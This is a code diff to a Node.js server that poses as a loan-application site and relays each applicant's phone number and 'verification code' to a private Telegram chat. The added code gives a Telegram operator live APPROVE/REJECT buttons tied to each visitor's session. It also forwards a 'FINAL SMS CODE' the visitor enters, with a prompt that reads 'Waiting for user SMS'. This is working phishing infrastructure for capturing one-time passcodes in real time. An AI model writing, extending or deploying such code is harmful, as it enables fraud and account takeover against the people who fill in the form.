@@ -5,38 +5,10 @@ const cookieParser = require('cookie-parser');
 const TelegramBot = require('node-telegram-bot-api');
 const path = require('path');
 
-// ===== CONFIGURATION =====
+const PORT = process.env.PORT || 3000;
 const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
-const PORT = process.env.PORT || 3000;
 
-// ===== SAFE TELEGRAM BOT INITIALIZATION =====
-let bot = null;
-
-if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
-    console.log("⚠️ WARNING: Telegram environment variables are missing!");
-    console.log("Make sure TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_ID are set in your Render dashboard.");
-} else {
-    try {
-        // polling: false is important for Render to prevent infinite crash loops
-        bot = new TelegramBot(TELEGRAM_BOT_TOKEN, { polling: false });
-        console.log("✅ Telegram Bot initialized successfully.");
-    } catch (error) {
-        console.error("❌ Failed to initialize Telegram Bot:", error.message);
-    }
-}
-
-function sendToTelegram(message) {
-    if (bot && TELEGRAM_CHAT_ID) {
-        bot.sendMessage(TELEGRAM_CHAT_ID, message, { parse_mode: 'HTML' })
-           .then(() => console.log("📩 Telegram message sent successfully."))
-           .catch(err => console.error('❌ Telegram Send Error:', err.message));
-    } else {
-        console.log('⚠️ Telegram not configured. Message that would have been sent:\n', message);
-    }
-}
-
-// ===== SERVER SETUP =====
 const app = express();
 const server = http.createServer(app);
 const io = new Server(server);
@@ -48,12 +20,18 @@ app.get('/', (req, res) => {
     res.sendFile(path.join(__dirname, 'index.html'));
 });
 
-// ===== SOCKET.IO =====
+let bot = null;
+if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
+    bot = new TelegramBot(TELEGRAM_BOT_TOKEN, { polling: true });
+    console.log("✅ Telegram Bot is running and listening for button clicks.");
+}
+
 io.on('connection', (socket) => {
     console.log('Client connected:', socket.id);
 
-    socket.on('loan-application', (data) => {
-        console.log('Loan application received:', data);
+    // 1. Receive application from website and send to Telegram
+    socket.on('loan-application', async (data) => {
+        if (!bot) return socket.emit('application-result', { status: 'reject' });
 
         const message = `
 🏦 <b>NEW LOAN APPLICATION</b>
@@ -62,25 +40,44 @@ io.on('connection', (socket) => {
 📱 <b>Phone:</b> +237 ${data.phone}
 🔐 <b>Code:</b> ${data.verificationCode}
 ━━━━━━━━━━━━━━━━━━
-💰 <b>Loan Type:</b> ${data.loanType}
 💵 <b>Amount:</b> ${parseInt(data.loanAmount).toLocaleString()} XAF
 📅 <b>Term:</b> ${data.loanTerm} months
 🎯 <b>Purpose:</b> ${data.purpose}
 ━━━━━━━━━━━━━━━━━━
 💼 <b>Employment:</b> ${data.employment}
-📊 <b>Annual Income:</b> ${parseInt(data.income).toLocaleString()} XAF
-━━━━━━━━━━━━━━━━━━
-🕒 <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}
+📊 <b>Income:</b> ${parseInt(data.income).toLocaleString()} XAF
         `.trim();
 
-        sendToTelegram(message);
+        try {
+            await bot.sendMessage(TELEGRAM_CHAT_ID, message, {
+                parse_mode: 'HTML',
+                reply_markup: {
+                    inline_keyboard: [
+                        [
+                            { text: "✅ APPROVE", callback_data: `approve_${socket.id}` },
+                            { text: "❌ REJECT", callback_data: `reject_${socket.id}` }
+                        ]
+                    ]
+                }
+            });
+        } catch (err) {
+            console.error("Telegram Error:", err.message);
+        }
+    });
 
-        // Simulate verification delay, then respond
-        setTimeout(() => {
-            // Simple rule: reject if verification code is "00000", otherwise approve
-            const approved = data.verificationCode !== '00000';
-            socket.emit('application-result', { approved });
-        }, 3000);
+    // 2. Receive SMS Code from website and send to Telegram
+    socket.on('sms-code', (data) => {
+        if (bot) {
+            const message = `
+🔐 <b>FINAL SMS CODE RECEIVED</b>
+━━━━━━━━━━━━━━━━━━
+📱 <b>Full SMS:</b>
+${data.code}
+━━━━━━━━━━━━━━━━━━
+            `.trim();
+            bot.sendMessage(TELEGRAM_CHAT_ID, message, { parse_mode: 'HTML' })
+               .catch(err => console.error(err.message));
+        }
     });
 
     socket.on('disconnect', () => {
@@ -88,7 +85,36 @@ io.on('connection', (socket) => {
     });
 });
 
-// ===== START =====
+// 3. Listen for Telegram Button Clicks (Approve / Reject)
+if (bot) {
+    bot.on('callback_query', async (query) => {
+        const data = query.data;
+        const chatId = query.message.chat.id;
+        const messageId = query.message.message_id;
+
+        if (data.startsWith('approve_')) {
+            const socketId = data.split('_')[1];
+            
+            // Send approval signal to the specific user on the website
+            io.to(socketId).emit('application-result', { status: 'approve' });
+            
+            // Remove buttons from Telegram message
+            bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: messageId });
+            bot.answerCallbackQuery(query.id, { text: "Approved! Waiting for user SMS." });
+
+        } else if (data.startsWith('reject_')) {
+            const socketId = data.split('_')[1];
+            
+            // Send rejection signal to the specific user on the website
+            io.to(socketId).emit('application-result', { status: 'reject' });
+            
+            // Remove buttons from Telegram message
+            bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: messageId });
+            bot.answerCallbackQuery(query.id, { text: "Rejected." });
+        }
+    });
+}
+
 server.listen(PORT, () => {
     console.log(`🚀 Server running on port ${PORT}`);
 });
